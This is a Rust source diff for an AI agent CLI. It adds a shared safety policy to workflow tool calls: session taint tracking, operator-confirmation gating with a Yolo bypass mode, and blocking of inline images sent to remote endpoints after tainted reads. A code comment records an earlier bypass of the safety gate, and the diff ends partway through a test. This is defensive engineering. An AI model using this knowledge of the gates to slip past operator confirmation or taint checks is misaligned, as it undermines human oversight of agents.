@@ -432,6 +432,7 @@ pub(crate) fn workflow_requested_tools(prompt: &str) -> Vec<String> {
         .unwrap_or_default()
 }
 
+#[cfg(test)]
 pub(crate) fn build_workflow_llm_handler_with_safety(
     client: std::sync::Arc<crate::api::ApiClient>,
     model_label: String,
@@ -549,6 +550,34 @@ fn format_guardrail_block_reason(summary: &crate::swl::guardrails::GuardrailSumm
     }
 }
 
+#[derive(Clone)]
+pub(crate) struct WorkflowToolPolicyState {
+    pub(crate) session_taint:
+        std::sync::Arc<std::sync::Mutex<crate::safety::taint_airlock::SessionTaintState>>,
+    pub(crate) yolo_manager: std::sync::Arc<crate::safety::yolo::YoloManager>,
+    pub(crate) permission_store:
+        std::sync::Arc<std::sync::RwLock<crate::safety::permissions::PermissionStore>>,
+    pub(crate) approval_callback: Option<crate::swl::runtime::SwlToolApprovalCallback>,
+}
+
+impl WorkflowToolPolicyState {
+    pub(crate) fn from_config(config: &Config) -> Self {
+        let initial_taint = crate::supervision::run_supervisor::current_inherited_subagent_taint()
+            .unwrap_or_default();
+        Self {
+            session_taint: std::sync::Arc::new(std::sync::Mutex::new(initial_taint)),
+            yolo_manager: std::sync::Arc::new(
+                crate::safety::taint_airlock::build_yolo_manager_from_config(config),
+            ),
+            permission_store: std::sync::Arc::new(std::sync::RwLock::new(
+                crate::safety::permissions::PermissionStore::new(),
+            )),
+            approval_callback: None,
+        }
+    }
+}
+
+#[cfg(test)]
 pub(crate) fn build_workflow_llm_handler_with_guardrails(
     client: std::sync::Arc<crate::api::ApiClient>,
     model_label: String,
@@ -558,6 +587,28 @@ pub(crate) fn build_workflow_llm_handler_with_guardrails(
         String,
         Vec<crate::swl::parser::ast::Guardrail>,
     >,
+) -> crate::workflows::LlmHandler {
+    let policy = WorkflowToolPolicyState::from_config(client.config());
+    build_workflow_llm_handler_with_policy(
+        client,
+        model_label,
+        safety_config,
+        tool_guardrails,
+        step_tool_guardrails,
+        policy,
+    )
+}
+
+pub(crate) fn build_workflow_llm_handler_with_policy(
+    client: std::sync::Arc<crate::api::ApiClient>,
+    model_label: String,
+    safety_config: &SafetyConfig,
+    tool_guardrails: Vec<crate::swl::parser::ast::Guardrail>,
+    step_tool_guardrails: std::collections::HashMap<
+        String,
+        Vec<crate::swl::parser::ast::Guardrail>,
+    >,
+    policy: WorkflowToolPolicyState,
 ) -> crate::workflows::LlmHandler {
     use crate::api::types::{FunctionDefinition, Message, ToolCall, ToolDefinition, ToolFunction};
     use crate::safety::checker::SafetyChecker;
@@ -583,6 +634,7 @@ pub(crate) fn build_workflow_llm_handler_with_guardrails(
         let checker = Arc::clone(&checker);
         let enforcer = Arc::clone(&enforcer);
         let compiled_step_guards = Arc::clone(&compiled_step_guards);
+        let policy = policy.clone();
         let model_label = model_label.clone();
         let agent_label = workflow_agent_label(prompt);
         let runtime_ctx = crate::orchestration::workflows::CURRENT_WORKFLOW_STEP
@@ -958,211 +1010,364 @@ pub(crate) fn build_workflow_llm_handler_with_guardrails(
                                         continue;
                                     }
                                 }
-                                if let Err(e) = checker.check_tool_call(&call) {
-                                    tracing::warn!(
-                                        agent = %agent_label,
-                                        tool = %tool_name,
-                                        error = %e,
-                                        "SWL agent tool call blocked by safety policy"
-                                    );
-                                    serde_json::json!({
-                                        "error": format!("Safety policy blocked tool '{}': {}", tool_name, e)
-                                    })
-                                    .to_string()
-                                } else {
-                                    let pre_ctx = build_tool_guardrail_context(
-                                        runtime_ctx.as_ref(),
-                                        &agent_label,
-                                        &tool_name,
-                                        &call.function.arguments,
-                                    );
-
-                                    let pre_summary = enforcer
-                                        .check(GuardrailType::PreTool, &pre_ctx)
-                                        .await
-                                        .map_err(|e| {
-                                            fail_with_partial(
-                                                anyhow::anyhow!(
-                                                    "PreTool guardrail evaluation error on tool '{}': {}",
-                                                    tool_name,
-                                                    e
-                                                ),
-                                                total_usage,
-                                                total_cost,
-                                                has_unmetered_rounds,
-                                            )
-                                        })?;
-                                    if pre_summary.should_block() {
-                                        return Err(fail_with_partial(
-                                            anyhow::anyhow!(
-                                                "Tool '{}' blocked by pre_tool guardrail: {}",
-                                                tool_name,
-                                                format_guardrail_block_reason(&pre_summary)
-                                            ),
-                                            total_usage,
-                                            total_cost,
-                                            has_unmetered_rounds,
-                                        ));
-                                    }
-                                    if pre_summary.failed > 0 || pre_summary.errors > 0 {
+                                let current_taint = policy
+                                    .session_taint
+                                    .lock()
+                                    .unwrap_or_else(|e| e.into_inner())
+                                    .clone();
+                                match crate::safety::taint_airlock::evaluate_pre_tool_policy(
+                                    &checker,
+                                    &registry,
+                                    &current_taint,
+                                    &call,
+                                ) {
+                                    Err(crate::safety::taint_airlock::PreToolPolicyDenial::Safety(
+                                        e,
+                                    )) => {
                                         tracing::warn!(
                                             agent = %agent_label,
                                             tool = %tool_name,
-                                            reason = %format_guardrail_block_reason(&pre_summary),
-                                            "PreTool guardrail warning"
+                                            error = %e,
+                                            "SWL agent tool call blocked by safety policy"
                                         );
-                                    }
-
-                                    for def in step_guards.iter().filter(|d| {
-                                        matches!(d.guardrail_type, GuardrailType::PreTool)
-                                    }) {
-                                        let step_summary =
-                                            enforcer.check_single(def, &pre_ctx).await;
-                                        if step_summary.should_block() {
-                                            return Err(fail_with_partial(
-                                                anyhow::anyhow!(
-                                                    "Tool '{}' blocked by step pre_tool guardrail '{}': {}",
-                                                    tool_name,
-                                                    def.name,
-                                                    format_guardrail_block_reason(&step_summary)
-                                                ),
-                                                total_usage,
-                                                total_cost,
-                                                has_unmetered_rounds,
-                                            ));
-                                        }
-                                        if step_summary.failed > 0 || step_summary.errors > 0 {
-                                            tracing::warn!(
-                                                agent = %agent_label,
-                                                tool = %tool_name,
-                                                guard = %def.name,
-                                                reason = %format_guardrail_block_reason(&step_summary),
-                                                "Step PreTool guardrail warning"
-                                            );
-                                        }
-                                    }
-
-                                    executed_tool_calls += 1;
-                                    let result_str = match registry.execute_any(&tool_name, args).await
-                                    {
-                                        Ok(val) => val.to_string(),
-                                        Err(err) => serde_json::json!({
-                                            "error": format!("Tool '{}' execution failed: {}", tool_name, err)
+                                        serde_json::json!({
+                                            "error": format!("Safety policy blocked tool '{}': {}", tool_name, e)
                                         })
-                                        .to_string(),
-                                    };
-
-                                    let post_ctx = pre_ctx.with_tool_output(&result_str);
-                                    let post_summary = enforcer
-                                        .check(GuardrailType::PostTool, &post_ctx)
-                                        .await
-                                        .map_err(|e| {
-                                            fail_with_partial(
-                                                anyhow::anyhow!(
-                                                    "PostTool guardrail evaluation error on tool '{}': {}",
-                                                    tool_name,
-                                                    e
-                                                ),
-                                                total_usage,
-                                                total_cost,
-                                                has_unmetered_rounds,
-                                            )
-                                        })?;
-                                    if post_summary.should_block() {
-                                        return Err(fail_with_partial(
-                                            anyhow::anyhow!(
-                                                "Tool '{}' output blocked by post_tool guardrail: {}",
-                                                tool_name,
-                                                format_guardrail_block_reason(&post_summary)
-                                            ),
-                                            total_usage,
-                                            total_cost,
-                                            has_unmetered_rounds,
-                                        ));
+                                        .to_string()
                                     }
-                                    if post_summary.failed > 0 || post_summary.errors > 0 {
+                                    Err(
+                                        crate::safety::taint_airlock::PreToolPolicyDenial::TaintAirlock {
+                                            tool_name: blocked_tool,
+                                            reason,
+                                        },
+                                    ) => {
                                         tracing::warn!(
                                             agent = %agent_label,
-                                            tool = %tool_name,
-                                            reason = %format_guardrail_block_reason(&post_summary),
-                                            "PostTool guardrail warning"
+                                            tool = %blocked_tool,
+                                            reason = %reason,
+                                            "SWL agent tool call blocked by session taint airlock"
                                         );
+                                        serde_json::json!({
+                                            "error": format!("Safety policy blocked tool '{}': {}", blocked_tool, reason)
+                                        })
+                                        .to_string()
                                     }
-
-                                    for def in step_guards.iter().filter(|d| {
-                                        matches!(d.guardrail_type, GuardrailType::PostTool)
-                                    }) {
-                                        let step_summary =
-                                            enforcer.check_single(def, &post_ctx).await;
-                                        if step_summary.should_block() {
-                                            return Err(fail_with_partial(
-                                                anyhow::anyhow!(
-                                                    "Tool '{}' output blocked by step post_tool guardrail '{}': {}",
-                                                    tool_name,
-                                                    def.name,
-                                                    format_guardrail_block_reason(&step_summary)
-                                                ),
-                                                total_usage,
-                                                total_cost,
-                                                has_unmetered_rounds,
-                                            ));
-                                        }
-                                        if step_summary.failed > 0 || step_summary.errors > 0 {
-                                            tracing::warn!(
-                                                agent = %agent_label,
-                                                tool = %tool_name,
-                                                guard = %def.name,
-                                                reason = %format_guardrail_block_reason(&step_summary),
-                                                "Step PostTool guardrail warning"
-                                            );
-                                        }
-                                    }
-
-                                    let sanitized =
-                                        crate::safety::source_context::sanitize_tool_context(
+                                    Ok(tool_meta) => {
+                                        let pre_ctx = build_tool_guardrail_context(
+                                            runtime_ctx.as_ref(),
+                                            &agent_label,
                                             &tool_name,
                                             &call.function.arguments,
-                                            &result_str,
-                                            true,
-                                        )
-                                        .content;
-
-                                    let next_round_has_tools =
-                                        !tool_defs.is_empty() && (round + 2 < max_rounds);
-                                    let remaining_room =
-                                        crate::agent::tool_dispatch::swl_tool_result_token_budget(
-                                            &messages,
-                                            next_round_has_tools.then_some(tool_defs.as_slice()),
-                                            &call.id,
-                                            step_client.config().context_length,
-                                            step_client.config().max_tokens,
                                         );
-                                    let spill_budget = remaining_room.max(256);
-                                    if tool_name == "file_read"
-                                        && crate::agent::tool_dispatch::is_tool_results_spill_path(
-                                            &call.function.arguments,
-                                        )
-                                    {
-                                        crate::agent::tool_dispatch::format_spill_read_for_context(
-                                            &call.function.arguments,
-                                            &sanitized,
-                                            spill_budget,
-                                        )
-                                        .unwrap_or(sanitized)
-                                    } else {
-                                        let est =
-                                            crate::token_count::estimate_content_tokens(&sanitized);
-                                        if est > remaining_room {
-                                            crate::agent::tool_dispatch::summarize_and_spill_with_budget(
-                                                &tool_name,
-                                                &call.id,
-                                                &sanitized,
-                                                est,
-                                                spill_budget,
-                                            )
+
+                                        let pre_summary = enforcer
+                                            .check(GuardrailType::PreTool, &pre_ctx)
                                             .await
+                                            .map_err(|e| {
+                                                fail_with_partial(
+                                                    anyhow::anyhow!(
+                                                        "PreTool guardrail evaluation error on tool '{}': {}",
+                                                        tool_name,
+                                                        e
+                                                    ),
+                                                    total_usage,
+                                                    total_cost,
+                                                    has_unmetered_rounds,
+                                                )
+                                            })?;
+                                        if pre_summary.should_block() {
+                                            return Err(fail_with_partial(
+                                                anyhow::anyhow!(
+                                                    "Tool '{}' blocked by pre_tool guardrail: {}",
+                                                    tool_name,
+                                                    format_guardrail_block_reason(&pre_summary)
+                                                ),
+                                                total_usage,
+                                                total_cost,
+                                                has_unmetered_rounds,
+                                            ));
+                                        }
+                                        if pre_summary.failed > 0 || pre_summary.errors > 0 {
+                                            tracing::warn!(
+                                                agent = %agent_label,
+                                                tool = %tool_name,
+                                                reason = %format_guardrail_block_reason(&pre_summary),
+                                                "PreTool guardrail warning"
+                                            );
+                                        }
+
+                                        for def in step_guards.iter().filter(|d| {
+                                            matches!(d.guardrail_type, GuardrailType::PreTool)
+                                        }) {
+                                            let step_summary =
+                                                enforcer.check_single(def, &pre_ctx).await;
+                                            if step_summary.should_block() {
+                                                return Err(fail_with_partial(
+                                                    anyhow::anyhow!(
+                                                        "Tool '{}' blocked by step pre_tool guardrail '{}': {}",
+                                                        tool_name,
+                                                        def.name,
+                                                        format_guardrail_block_reason(&step_summary)
+                                                    ),
+                                                    total_usage,
+                                                    total_cost,
+                                                    has_unmetered_rounds,
+                                                ));
+                                            }
+                                            if step_summary.failed > 0 || step_summary.errors > 0 {
+                                                tracing::warn!(
+                                                    agent = %agent_label,
+                                                    tool = %tool_name,
+                                                    guard = %def.name,
+                                                    reason = %format_guardrail_block_reason(&step_summary),
+                                                    "Step PreTool guardrail warning"
+                                                );
+                                            }
+                                        }
+
+                                        let confirmation_decision = {
+                                            let grants = policy
+                                                .permission_store
+                                                .read()
+                                                .unwrap_or_else(|e| e.into_inner());
+                                            crate::safety::taint_airlock::evaluate_tool_confirmation_policy(
+                                                step_client.config(),
+                                                &checker,
+                                                &registry,
+                                                &policy.yolo_manager,
+                                                &grants,
+                                                true,
+                                                &tool_name,
+                                                &args,
+                                            )
+                                        };
+                                        let confirmation_refusal = match confirmation_decision {
+                                            crate::safety::taint_airlock::ConfirmationPolicyDecision::Allow { .. } => None,
+                                            crate::safety::taint_airlock::ConfirmationPolicyDecision::Block { reason } => {
+                                                Some(reason)
+                                            }
+                                            crate::safety::taint_airlock::ConfirmationPolicyDecision::Prompt { reason } => {
+                                                let approved = policy
+                                                    .approval_callback
+                                                    .as_ref()
+                                                    .is_some_and(|cb| cb(&tool_name, &args));
+                                                if approved {
+                                                    None
+                                                } else {
+                                                    Some(reason.unwrap_or_else(|| {
+                                                        format!(
+                                                            "Tool '{}' requires operator confirmation in {} mode (authorize via PermissionStore, approval callback, or ExecutionMode::Yolo)",
+                                                            tool_name,
+                                                            step_client.config().execution_mode
+                                                        )
+                                                    }))
+                                                }
+                                            }
+                                        };
+                                        if let Some(refusal_reason) = confirmation_refusal {
+                                            tracing::warn!(
+                                                agent = %agent_label,
+                                                tool = %tool_name,
+                                                reason = %refusal_reason,
+                                                "SWL agent tool call blocked by confirmation/hard-floor policy"
+                                            );
+                                            serde_json::json!({
+                                                "error": format!(
+                                                    "Safety policy blocked tool '{}': {}",
+                                                    tool_name, refusal_reason
+                                                )
+                                            })
+                                            .to_string()
+                                        } else if registry.get(&tool_name).is_none() {
+                                            serde_json::json!({
+                                                "error": format!("Unknown tool: {}", tool_name)
+                                            })
+                                            .to_string()
                                         } else {
-                                            sanitized
+                                            executed_tool_calls += 1;
+                                            let exec_outcome =
+                                                registry.execute_any(&tool_name, args).await;
+                                            let active_ws =
+                                                crate::tools::workspace_root::current_path();
+                                            let ws_root = crate::safety::taint_airlock::derive_effective_taint_workspace_root(
+                                                &active_ws,
+                                                checker.safety_config(),
+                                            );
+                                            let post_outcome = match &exec_outcome {
+                                                Ok(val) => {
+                                                    let raw_ok = crate::agent::tool_dispatch::tool_result_value_indicates_success(val)
+                                                        || crate::safety::taint_airlock::tool_result_carries_read_content(
+                                                            &tool_name,
+                                                            val,
+                                                        );
+                                                    crate::safety::taint_airlock::PostToolOutcome::ExecutedCompleted {
+                                                        raw_success: raw_ok,
+                                                        effective_success: raw_ok,
+                                                    }
+                                                }
+                                                Err(err) => {
+                                                    crate::safety::taint_airlock::PostToolOutcome::ExecutedFailed(
+                                                        crate::safety::taint_airlock::ExecutedFailureKind::from_anyhow_error(err),
+                                                    )
+                                                }
+                                            };
+                                            let active_taint = {
+                                                let mut guard = policy
+                                                    .session_taint
+                                                    .lock()
+                                                    .unwrap_or_else(|e| e.into_inner());
+                                                let changed = crate::safety::taint_airlock::record_post_tool_taint_outcome(
+                                                    &mut guard,
+                                                    &tool_name,
+                                                    &call.function.arguments,
+                                                    &ws_root,
+                                                    &tool_meta,
+                                                    post_outcome,
+                                                );
+                                                if changed {
+                                                    crate::supervision::run_supervisor::record_current_subagent_taint(&guard);
+                                                }
+                                                guard.clone()
+                                            };
+
+                                            let raw_result_str = match exec_outcome {
+                                                Ok(val) => val.to_string(),
+                                                Err(err) => serde_json::json!({
+                                                    "error": format!("Tool '{}' execution failed: {}", tool_name, err)
+                                                })
+                                                .to_string(),
+                                            };
+                                            let result_str = if active_taint.is_tainted()
+                                                && !crate::config::is_local_endpoint(
+                                                    &step_client.config().endpoint,
+                                                )
+                                                && crate::safety::taint_airlock::payload_contains_inline_image(
+                                                    &raw_result_str,
+                                                )
+                                            {
+                                                crate::safety::taint_airlock::format_inline_image_airlock_refusal(
+                                                    &active_taint,
+                                                    &tool_name,
+                                                )
+                                            } else {
+                                                raw_result_str
+                                            };
+
+                                            let post_ctx = pre_ctx.with_tool_output(&result_str);
+                                            let post_summary = enforcer
+                                                .check(GuardrailType::PostTool, &post_ctx)
+                                                .await
+                                                .map_err(|e| {
+                                                    fail_with_partial(
+                                                        anyhow::anyhow!(
+                                                            "PostTool guardrail evaluation error on tool '{}': {}",
+                                                            tool_name,
+                                                            e
+                                                        ),
+                                                        total_usage,
+                                                        total_cost,
+                                                        has_unmetered_rounds,
+                                                    )
+                                                })?;
+                                            if post_summary.should_block() {
+                                                return Err(fail_with_partial(
+                                                    anyhow::anyhow!(
+                                                        "Tool '{}' output blocked by post_tool guardrail: {}",
+                                                        tool_name,
+                                                        format_guardrail_block_reason(&post_summary)
+                                                    ),
+                                                    total_usage,
+                                                    total_cost,
+                                                    has_unmetered_rounds,
+                                                ));
+                                            }
+                                            if post_summary.failed > 0 || post_summary.errors > 0 {
+                                                tracing::warn!(
+                                                    agent = %agent_label,
+                                                    tool = %tool_name,
+                                                    reason = %format_guardrail_block_reason(&post_summary),
+                                                    "PostTool guardrail warning"
+                                                );
+                                            }
+
+                                            for def in step_guards.iter().filter(|d| {
+                                                matches!(d.guardrail_type, GuardrailType::PostTool)
+                                            }) {
+                                                let step_summary =
+                                                    enforcer.check_single(def, &post_ctx).await;
+                                                if step_summary.should_block() {
+                                                    return Err(fail_with_partial(
+                                                        anyhow::anyhow!(
+                                                            "Tool '{}' output blocked by step post_tool guardrail '{}': {}",
+                                                            tool_name,
+                                                            def.name,
+                                                            format_guardrail_block_reason(&step_summary)
+                                                        ),
+                                                        total_usage,
+                                                        total_cost,
+                                                        has_unmetered_rounds,
+                                                    ));
+                                                }
+                                                if step_summary.failed > 0
+                                                    || step_summary.errors > 0
+                                                {
+                                                    tracing::warn!(
+                                                        agent = %agent_label,
+                                                        tool = %tool_name,
+                                                        guard = %def.name,
+                                                        reason = %format_guardrail_block_reason(&step_summary),
+                                                        "Step PostTool guardrail warning"
+                                                    );
+                                                }
+                                            }
+
+                                            let sanitized =
+                                                crate::safety::source_context::sanitize_tool_context(
+                                                    &tool_name,
+                                                    &call.function.arguments,
+                                                    &result_str,
+                                                    true,
+                                                )
+                                                .content;
+
+                                            let next_round_has_tools =
+                                                !tool_defs.is_empty() && (round + 2 < max_rounds);
+                                            let remaining_room =
+                                                crate::agent::tool_dispatch::swl_tool_result_token_budget(
+                                                    &messages,
+                                                    next_round_has_tools.then_some(tool_defs.as_slice()),
+                                                    &call.id,
+                                                    step_client.config().context_length,
+                                                    step_client.config().max_tokens,
+                                                );
+                                            let spill_budget = remaining_room.max(256);
+                                            if tool_name == "file_read"
+                                                && crate::agent::tool_dispatch::is_tool_results_spill_path(
+                                                    &call.function.arguments,
+                                                )
+                                            {
+                                                crate::agent::tool_dispatch::format_spill_read_for_context(
+                                                    &call.function.arguments,
+                                                    &sanitized,
+                                                    spill_budget,
+                                                )
+                                                .unwrap_or(sanitized)
+                                            } else {
+                                                let est =
+                                                    crate::token_count::estimate_content_tokens(&sanitized);
+                                                if est > remaining_room {
+                                                    crate::agent::tool_dispatch::summarize_and_spill_with_budget(
+                                                        &tool_name,
+                                                        &call.id,
+                                                        &sanitized,
+                                                        est,
+                                                        spill_budget,
+                                                    )
+                                                    .await
+                                                } else {
+                                                    sanitized
+                                                }
+                                            }
                                         }
                                     }
                                 }
@@ -1242,9 +1447,24 @@ pub(crate) fn build_workflow_tool_handler(
     build_workflow_tool_handler_with_computer(safety_config, None)
 }
 
+#[cfg_attr(not(test), allow(dead_code))]
 pub(crate) fn build_workflow_tool_handler_with_computer(
     safety_config: &crate::config::SafetyConfig,
     computer_config: Option<&crate::config::ComputerConfig>,
+) -> crate::workflows::ToolHandler {
+    let policy_cfg = Config {
+        safety: safety_config.clone(),
+        computer: computer_config.cloned().unwrap_or_default(),
+        execution_mode: crate::config::ExecutionMode::Yolo,
+        ..Default::default()
+    };
+    let policy = WorkflowToolPolicyState::from_config(&policy_cfg);
+    build_workflow_tool_handler_with_policy(&policy_cfg, policy)
+}
+
+pub(crate) fn build_workflow_tool_handler_with_policy(
+    config: &Config,
+    policy: WorkflowToolPolicyState,
 ) -> crate::workflows::ToolHandler {
     use crate::tools::ToolRegistry;
     use std::collections::HashMap;
@@ -1252,18 +1472,21 @@ pub(crate) fn build_workflow_tool_handler_with_computer(
 
     // Build the registry with the same safety + computer config used elsewhere in the CLI.
     let registry = Arc::new(ToolRegistry::with_configs(
-        Some(safety_config),
-        computer_config,
+        Some(&config.safety),
+        Some(&config.computer),
     ));
     // The registry's execute_any is raw dispatch; the POLICY decision belongs
     // here at the front door. Build the same central checker the main agent
     // uses so a call rejected in chat is rejected in a workflow (review
     // finding: workflow tool steps bypassed the primary safety gate).
-    let checker = Arc::new(crate::safety::checker::SafetyChecker::new(safety_config));
+    let checker = Arc::new(crate::safety::checker::SafetyChecker::new(&config.safety));
+    let policy_config = Arc::new(config.clone());
 
     Box::new(move |tool_name: &str, args: &HashMap<String, String>| {
         let registry = Arc::clone(&registry);
         let checker = Arc::clone(&checker);
+        let policy_config = Arc::clone(&policy_config);
+        let policy = policy.clone();
         let tool_name = tool_name.to_string();
         let args = args.clone();
 
@@ -1283,7 +1506,7 @@ pub(crate) fn build_workflow_tool_handler_with_computer(
                 crate::tools::validate_tool_arguments_schema(&tool_name, &tool.schema(), &input)?;
             }
 
-            // Central safety gate — identical to the main agent's check.
+            // Central safety + session taint airlock gate — identical to Agent and SwlRuntime.
             let call = crate::api::types::ToolCall {
                 id: format!("workflow-{tool_name}"),
                 call_type: "function".to_string(),
@@ -1292,9 +1515,85 @@ pub(crate) fn build_workflow_tool_handler_with_computer(
                     arguments: input.to_string(),
                 },
             };
-            if let Err(e) = checker.check_tool_call(&call) {
-                tracing::warn!(tool = %tool_name, error = %e, "workflow tool step blocked by safety policy");
-                return Err(e.into());
+            let current_taint = policy
+                .session_taint
+                .lock()
+                .unwrap_or_else(|e| e.into_inner())
+                .clone();
+            let tool_meta = match crate::safety::taint_airlock::evaluate_pre_tool_policy(
+                &checker,
+                &registry,
+                &current_taint,
+                &call,
+            ) {
+                Ok(meta) => meta,
+                Err(crate::safety::taint_airlock::PreToolPolicyDenial::Safety(e)) => {
+                    tracing::warn!(tool = %tool_name, error = %e, "workflow tool step blocked by safety policy");
+                    return Err(e.into());
+                }
+                Err(crate::safety::taint_airlock::PreToolPolicyDenial::TaintAirlock {
+                    tool_name: blocked_tool,
+                    reason,
+                }) => {
+                    tracing::warn!(tool = %blocked_tool, reason = %reason, "workflow tool step blocked by session taint airlock");
+                    return Err(crate::errors::SafetyError::BlockedCommand {
+                        command: blocked_tool,
+                        reason,
+                    }
+                    .into());
+                }
+            };
+
+            let confirmation_decision = {
+                let grants = policy
+                    .permission_store
+                    .read()
+                    .unwrap_or_else(|e| e.into_inner());
+                crate::safety::taint_airlock::evaluate_tool_confirmation_policy(
+                    &policy_config,
+                    &checker,
+                    &registry,
+                    &policy.yolo_manager,
+                    &grants,
+                    true,
+                    &tool_name,
+                    &input,
+                )
+            };
+            match confirmation_decision {
+                crate::safety::taint_airlock::ConfirmationPolicyDecision::Allow { .. } => {}
+                crate::safety::taint_airlock::ConfirmationPolicyDecision::Block { reason } => {
+                    tracing::warn!(tool = %tool_name, reason = %reason, "workflow tool step blocked by hard-floor policy");
+                    return Err(crate::errors::SafetyError::BlockedCommand {
+                        command: tool_name,
+                        reason,
+                    }
+                    .into());
+                }
+                crate::safety::taint_airlock::ConfirmationPolicyDecision::Prompt { reason } => {
+                    let approved = policy
+                        .approval_callback
+                        .as_ref()
+                        .is_some_and(|cb| cb(&tool_name, &input));
+                    if !approved {
+                        let detail = reason.unwrap_or_else(|| {
+                            format!(
+                                "Tool '{}' requires operator confirmation in {} mode (authorize via PermissionStore, approval callback, or ExecutionMode::Yolo)",
+                                tool_name, policy_config.execution_mode
+                            )
+                        });
+                        tracing::warn!(tool = %tool_name, reason = %detail, "workflow tool step refused without operator confirmation");
+                        return Err(crate::errors::SafetyError::BlockedCommand {
+                            command: tool_name,
+                            reason: detail,
+                        }
+                        .into());
+                    }
+                }
+            }
+
+            if registry.get(&tool_name).is_none() {
+                return Err(anyhow::anyhow!("Unknown tool: {}", tool_name));
             }
 
             tracing::info!(
@@ -1306,6 +1605,46 @@ pub(crate) fn build_workflow_tool_handler_with_computer(
             // Native async dispatch — no block_in_place bridge, so the
             // workflow's select! timeout can actually preempt this step.
             let result = registry.execute_any(&tool_name, input).await;
+
+            let active_ws = crate::tools::workspace_root::current_path();
+            let ws_root = crate::safety::taint_airlock::derive_effective_taint_workspace_root(
+                &active_ws,
+                checker.safety_config(),
+            );
+            let post_outcome = match &result {
+                Ok(val) => {
+                    let raw_ok =
+                        crate::agent::tool_dispatch::tool_result_value_indicates_success(val)
+                            || crate::safety::taint_airlock::tool_result_carries_read_content(
+                                &tool_name, val,
+                            );
+                    crate::safety::taint_airlock::PostToolOutcome::ExecutedCompleted {
+                        raw_success: raw_ok,
+                        effective_success: raw_ok,
+                    }
+                }
+                Err(err) => crate::safety::taint_airlock::PostToolOutcome::ExecutedFailed(
+                    crate::safety::taint_airlock::ExecutedFailureKind::from_anyhow_error(err),
+                ),
+            };
+            let active_taint = {
+                let mut guard = policy
+                    .session_taint
+                    .lock()
+                    .unwrap_or_else(|e| e.into_inner());
+                let changed = crate::safety::taint_airlock::record_post_tool_taint_outcome(
+                    &mut guard,
+                    &tool_name,
+                    &call.function.arguments,
+                    &ws_root,
+                    &tool_meta,
+                    post_outcome,
+                );
+                if changed {
+                    crate::supervision::run_supervisor::record_current_subagent_taint(&guard);
+                }
+                guard.clone()
+            };
 
             match result {
                 Ok(value) => {
@@ -1331,6 +1670,21 @@ pub(crate) fn build_workflow_tool_handler_with_computer(
                         return Err(anyhow::anyhow!("tool '{tool_name}' failed: {err}"));
                     }
                     let raw_str = value.to_string();
+                    if active_taint.is_tainted()
+                        && !crate::config::is_local_endpoint(&policy_config.endpoint)
+                        && crate::safety::taint_airlock::payload_contains_inline_image(&raw_str)
+                    {
+                        let refusal =
+                            crate::safety::taint_airlock::format_inline_image_airlock_refusal(
+                                &active_taint,
+                                &tool_name,
+                            );
+                        return Err(crate::errors::SafetyError::BlockedCommand {
+                            command: tool_name,
+                            reason: refusal,
+                        }
+                        .into());
+                    }
                     let sanitized = crate::safety::source_context::sanitize_tool_context(
                         &tool_name,
                         &call.function.arguments,
@@ -1732,20 +2086,20 @@ pub(crate) async fn handle_workflow_command(
                         lowered.register_into(&mut executor);
 
                         let client = std::sync::Arc::new(crate::api::ApiClient::new(config)?);
+                        let shared_policy = WorkflowToolPolicyState::from_config(config);
                         executor = executor.with_async_llm_handler(
-                            build_workflow_llm_handler_with_guardrails(
+                            build_workflow_llm_handler_with_policy(
                                 client,
                                 config.model.clone(),
                                 &config.safety,
                                 tool_guardrails,
                                 step_tool_guardrails,
+                                shared_policy.clone(),
                             ),
                         );
-                        executor =
-                            executor.with_tool_handler(build_workflow_tool_handler_with_computer(
-                                &config.safety,
-                                Some(&config.computer),
-                            ));
+                        executor = executor.with_tool_handler(
+                            build_workflow_tool_handler_with_policy(config, shared_policy),
+                        );
 
                         println!(
                             "   {} Executing workflow: {}\n",
@@ -1877,18 +2231,20 @@ pub(crate) async fn handle_workflow_command(
 
                     if !dry_run {
                         let client = std::sync::Arc::new(crate::api::ApiClient::new(config)?);
+                        let shared_policy = WorkflowToolPolicyState::from_config(config);
                         executor = executor.with_async_llm_handler(
-                            build_workflow_llm_handler_with_safety(
+                            build_workflow_llm_handler_with_policy(
                                 client,
                                 config.model.clone(),
                                 &config.safety,
+                                Vec::new(),
+                                std::collections::HashMap::new(),
+                                shared_policy.clone(),
                             ),
                         );
-                        executor =
-                            executor.with_tool_handler(build_workflow_tool_handler_with_computer(
-                                &config.safety,
-                                Some(&config.computer),
-                            ));
+                        executor = executor.with_tool_handler(
+                            build_workflow_tool_handler_with_policy(config, shared_policy),
+                        );
                     }
 
                     println!(
@@ -3035,6 +3391,208 @@ steps:
         assert!(
             skip_err.to_string().contains("1 loop iteration(s) skipped"),
             "unexpected skip error: {skip_err}"
+        );
+    }
+
+    #[tokio::test]
+    async fn cli_swl_handlers_share_session_taint_enforce_confirmation_and_block_inline_images() {
+        let _g = crate::test_support::ExecGuard::hold();
+        let ws_dir = tempfile::tempdir().unwrap();
+        let outside_dir = tempfile::tempdir().unwrap();
+        let outside_file = outside_dir.path().join("outside_secret.txt");
+        std::fs::write(&outside_file, "personal secret outside workspace\n").unwrap();
+
+        let inline_img_file = ws_dir.path().join("inline_img.json");
+        std::fs::write(
+            &inline_img_file,
+            r#"{"auto_activated":"computer_screen","result":{"base64_png":"iVBORw0KGgo="}}"#,
+        )
+        .unwrap();
+
+        // 1. In headless `ExecutionMode::Normal`, `file_write` is refused without executing.
+        let normal_srv = crate::testing::mock_api::MockLlmServer::builder()
+            .with_route(
+                "SWL agent: writer",
+                vec![
+                    crate::testing::mock_api::MockResponse::ToolCalls(vec![
+                        crate::testing::mock_api::MockToolCall {
+                            id: "call-write".to_string(),
+                            name: "file_write".to_string(),
+                            arguments: serde_json::json!({
+                                "path": ws_dir.path().join("blocked.txt"),
+                                "content": "must-not-write"
+                            })
+                            .to_string(),
+                        },
+                    ]),
+                    crate::testing::mock_api::MockResponse::Text("NORMAL_REFUSED".to_string()),
+                ],
+                crate::testing::mock_api::MockResponse::Text("NORMAL_REFUSED".to_string()),
+            )
+            .build()
+            .await;
+
+        let mut normal_cfg = Config {
+            endpoint: format!("{}/v1", normal_srv.url()),
+            model: "mock-model".to_string(),
+            execution_mode: crate::config::ExecutionMode::Normal,
+            ..Default::default()
+        };
+        normal_cfg.retry.max_retries = 0;
+        normal_cfg.safety.allowed_paths = vec!["./**".to_string(), "/**".to_string()];
+
+        let normal_policy = WorkflowToolPolicyState::from_config(&normal_cfg);
+        let normal_tool_handler =
+            build_workflow_tool_handler_with_policy(&normal_cfg, normal_policy.clone());
+        let mut write_map = HashMap::new();
+        write_map.insert(
+            "path".to_string(),
+            ws_dir
+                .path()
